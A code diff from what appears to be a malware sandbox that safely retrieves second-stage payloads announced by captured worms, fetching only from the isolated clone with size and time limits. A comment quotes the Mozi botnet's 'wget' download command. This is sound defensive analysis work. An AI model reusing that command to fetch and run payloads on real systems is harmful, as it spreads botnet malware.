@@ -645,7 +645,92 @@ def _charge_vue(proc: dict, noms: set[str]) -> bool:
     return bool(premier) and os.path.basename(premier) in noms
 
 
-def _evaluer_execution(rapport: dict, clone, veille, fin: float) -> None:
+# Seconde charge (#4655) : un ver annonce son propre serveur (Mozi : « wget http://%s:%d/Mozi.m » dans ses
+# exploits). On ne suit l'annonce QUE vers le clone lui-même (adresse annoncée ignorée), par le pont, borné.
+_URL_ANNONCEE = re.compile(rb"https?://[A-Za-z0-9.-]{1,253}:([0-9]{1,5})/([A-Za-z0-9][A-Za-z0-9._-]{0,63})")
+SECONDE_MAX = 20 << 20
+SECONDES_MAX = 3
+LECTURE_C2_MAX = 4 << 20
+
+
+def _annonces(dossier: Path) -> list[tuple[int, str]]:
+    """(port, nom) annoncés dans ce que le puits a reçu de la victime (c2/*, flux.jsonl), 3 au plus, du plus vu."""
+    compte: dict[tuple[int, str], int] = {}
+    lu = 0
+    fichiers = sorted((dossier / "c2").glob("*"))[:2000] + [dossier / "flux.jsonl"]
+    for f in fichiers:
+        if lu >= LECTURE_C2_MAX:
+            break
+        try:
+            fd = os.open(f, os.O_RDONLY | os.O_NOFOLLOW)
+        except OSError:
+            continue
+        with os.fdopen(fd, "rb") as h:
+            b = h.read(min(1 << 20, LECTURE_C2_MAX - lu))
+        lu += len(b)
+        for port, nom in _URL_ANNONCEE.findall(b.replace(b"%20", b" ")):
+            k = (int(port), nom.decode())
+            if 1 <= k[0] <= 65535 and ".." not in k[1]:
+                compte[k] = compte.get(k, 0) + 1
+    return [k for k, _ in sorted(compte.items(), key=lambda x: -x[1])][:SECONDES_MAX]
+
+
+def _tirer_seconde(adresse: str, port: int, nom: str, dossier: Path) -> dict:
+    """GET http://<clone>:port/nom par le pont (jamais l'adresse annoncée), 20 Mo et 10 s au plus."""
+    res = {"port": port, "nom": nom, "statut": "echec", "taille": None, "sha256": None}
+    if not rejeu_reseau._cible_ok(adresse):
+        res["statut"] = "cible_hors_pont"
+        return res
+    h, corps = hashlib.sha256(), b""
+    try:
+        with socket.create_connection((adresse, port), timeout=5) as s:
+            s.settimeout(10)
+            s.sendall(f"GET /{nom} HTTP/1.0\r\nHost: {adresse}:{port}\r\nUser-Agent: Wget\r\n\r\n".encode())
+            fin = time.monotonic() + 10
+            while len(corps) <= SECONDE_MAX + 65536 and time.monotonic() < fin:
+                d = s.recv(65536)
+                if not d:
+                    break
+                corps += d
+    except OSError:
+        return res
+    tete, _, charge = corps.partition(b"\r\n\r\n")
+    if not tete.startswith(b"HTTP/") or b" 200" not in tete.split(b"\r\n", 1)[0] or not charge \
+            or len(charge) > SECONDE_MAX:
+        res["statut"] = "refus_ou_vide"
+        return res
+    h.update(charge)
+    sha = h.hexdigest()
+    d = dossier / "secondes"
+    d.mkdir(mode=0o750, exist_ok=True)
+    _ecrire_octets(d / sha, charge)
+    res.update(statut="tiree", taille=len(charge), sha256=sha)
+    return res
+
+
+def _ecrire_octets(chemin: Path, b: bytes) -> None:
+    tmp = chemin.with_name(f".{chemin.name}.{os.getpid()}")
+    fd = os.open(tmp, os.O_WRONLY | os.O_CREAT | os.O_EXCL | os.O_NOFOLLOW, 0o640)
+    with os.fdopen(fd, "wb") as f:
+        f.write(b)
+    os.replace(tmp, chemin)
+
+
+def _suivre_annonces(rapport: dict, clone, dossier: Path) -> None:
+    faits = {(x["port"], x["nom"]) for x in rapport.setdefault("secondes_charges", []) if x["statut"] == "tiree"}
+    tentes = {(x["port"], x["nom"]) for x in rapport["secondes_charges"]}
+    shas = {c.get("sha256") for c in rapport.get("catalogue") or [] if isinstance(c, dict)}
+    for port, nom in _annonces(dossier):
+        if (port, nom) in faits or len(rapport["secondes_charges"]) >= 2 * SECONDES_MAX:
+            continue
+        r = _tirer_seconde(clone.adresse, port, nom, dossier)
+        r["identique_a_la_charge"] = r["sha256"] in shas if r["sha256"] else None
+        if (port, nom) in tentes:
+            rapport["secondes_charges"] = [x for x in rapport["secondes_charges"] if (x["port"], x["nom"]) != (port, nom)]
+        rapport["secondes_charges"].append(r)
+
+
+def _evaluer_execution(rapport: dict, clone, veille, fin: float, dossier: Path | None = None) -> None:
     """Évaluation EXPLICITE de l'exécution de la charge servie (#4655) jusqu'à `fin` (monotonic) : relevés des
     processus du clone vus de l'hôte (verbe root `processus`). Statut : executee (preuves) | non_vue (relevés faits,
     aucun processus de la charge) | non_evaluee (aucun relevé lisible)."""
@@ -666,6 +751,8 @@ def _evaluer_execution(rapport: dict, clone, veille, fin: float) -> None:
                         and x.get("pid") not in {p["pid"] for p in ev["preuves"]}:
                     ev["preuves"].append({k: x.get(k) for k in ("pid", "exe", "cmdline", "comm")})
             ev["statut"] = "executee" if ev["preuves"] else "non_vue"
+        if dossier is not None and ev["statut"] == "executee":
+            _suivre_annonces(rapport, clone, dossier)
         reste = fin - time.monotonic()
         if reste <= 0:
             return
@@ -740,7 +827,7 @@ def _passer_verrouille(c: Chemins, modele: modeles.Modele, info: dict, duree: in
         if tenir:  # la victime peut fermer la session (charge qui tue telnetd) : l'observation continue
             tenue = rapport["scenario"].get("tenue") if isinstance(rapport["scenario"], dict) else 0
             reste = max(0.0, tenir - (tenue if isinstance(tenue, (int, float)) else 0))
-            _evaluer_execution(rapport, clone, veille, time.monotonic() + min(reste, max(0.0, clone.restant() - RESERVE_REDEMARRAGE)))
+            _evaluer_execution(rapport, clone, veille, time.monotonic() + min(reste, max(0.0, clone.restant() - RESERVE_REDEMARRAGE)), dossier)
         if emule:  # victime « enregistrée » (rejeu du scénario) : nous jouons le C2, une commande par geste
             _phase_emulee(c, ident, clone, veille, emule, rapport)
         if capture:  # close AVANT l'arrêt : le veth disparaît avec le clone
